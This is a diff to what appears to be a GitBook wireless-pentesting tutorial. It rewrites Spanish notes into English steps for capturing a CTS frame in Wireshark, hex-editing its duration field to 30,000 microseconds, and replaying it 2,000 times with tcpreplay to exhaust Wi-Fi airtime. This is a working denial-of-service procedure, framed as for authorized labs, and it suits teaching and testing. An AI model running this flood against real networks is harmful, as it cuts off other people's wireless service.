@@ -133,7 +133,7 @@ The exported file may not contain the expected frame. In that case, capture dire
 
 ### Capture directly with Wireshark
 
-porque si no no funciona
+Capture directly when the exported file does not contain the expected CTS frame.
 
 Open Wireshark, select the `wlan0mon` interface, and apply the CTS display filter:
 
@@ -145,8 +145,74 @@ wlan.fc.type_subtype==28
 
 <figure><img src="../../.gitbook/assets/{69AE25D8-57F9-45B4-BDB6-526FF1ABED20}.png" alt=""><figcaption></figcaption></figure>
 
-y por exempl ocomos el primero y nos devuelve 106 microseugndos&#x20;
+For example, the first frame shows a duration of 132 microseconds. Confirm that its destination address matches the authorized test access point.
 
-<figure><img src="../../.gitbook/assets/{E566815A-9731-4E36-AFC4-15E6F43CF6DA}.png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/{0E68F015-660F-4787-9FDD-253A19173820}.png" alt=""><figcaption></figcaption></figure>
 
-klo exportamos como&#x20;
+Export the selected frame as `ctsframe.pcap`.
+
+Open the file and locate the duration value. The bytes after the 12-character MAC address are `84 00`.
+
+{% code overflow="wrap" %}
+```bash
+ghex ctsframe.pcap > /dev/null 2>&1 &
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/{1C5725CF-AAD4-4583-8351-9F97B600C784}.png" alt=""><figcaption></figcaption></figure>
+
+Converting `0x0084` to decimal produces the same value shown in the packet: 132.
+
+{% code overflow="wrap" %}
+```
+python 
+
+0x0084
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/{92A2A5B4-9573-4147-89C7-36FB890F5E2F}.png" alt=""><figcaption></figcaption></figure>
+
+Convert 30000 to hexadecimal:
+
+{% code overflow="wrap" %}
+```python
+python
+
+hex(30000)
+```
+{% endcode %}
+
+The result is:
+
+* 0x7530
+
+<figure><img src="../../.gitbook/assets/{4B610428-0F06-4222-862A-2510B08995F4}.png" alt=""><figcaption></figcaption></figure>
+
+For an authorized lab test, replace `84 00` with `30 75`. The bytes use little-endian order.
+
+<figure><img src="../../.gitbook/assets/{6B478B0A-AAD7-4C45-800C-9BEFB89265AD}.png" alt=""><figcaption></figcaption></figure>
+
+Open the capture again to verify the change:
+
+{% code overflow="wrap" %}
+```bash
+wireshark ctsframe.pcap  > /dev/null 2>&1 & disown
+```
+{% endcode %}
+
+Wireshark now shows a duration of 30,000 microseconds.
+
+<figure><img src="../../.gitbook/assets/{CF7AAF3A-4C86-46A0-B655-83081F129D76}.png" alt=""><figcaption></figcaption></figure>
+
+Use the following command only in an isolated, authorized lab. It repeatedly transmits the test frame to measure controlled network impact.
+
+{% code overflow="wrap" %}
+```bash
+tcpreplay --intf1=wlan0mon --topspeed --loop=2000 ctsframe.pcap 2>/dev/null 
+```
+{% endcode %}
+
+The command loops through 2,000 packets. Each packet advertises a 30,000-microsecond duration, which can exhaust available airtime.
+
+<figure><img src="../../.gitbook/assets/{16E5A880-97BA-4D46-B71C-A6BCF5159476}.png" alt=""><figcaption></figcaption></figure>
